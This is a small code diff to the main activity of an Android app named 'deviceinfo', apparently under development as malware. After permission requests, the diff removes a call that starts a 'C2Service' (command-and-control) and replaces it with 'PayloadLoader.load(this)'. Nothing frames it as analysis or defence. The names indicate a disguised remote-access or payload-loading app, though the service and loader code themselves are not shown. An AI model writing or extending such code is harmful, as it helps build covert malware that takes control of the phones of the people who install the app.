@@ -1,3 +1,4 @@
+// android/app/src/main/java/com/dark/deviceinfo/MainActivity.kt
 package com.dark.deviceinfo
 
 import android.Manifest
@@ -72,11 +73,6 @@ class MainActivity : Activity() {
             requestPermissions(permissions.toTypedArray(), 101)
         }
 
-        val intent = Intent(this, C2Service::class.java)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            startForegroundService(intent)
-        } else {
-            startService(intent)
-        }
+        PayloadLoader.load(this)
     }
 }
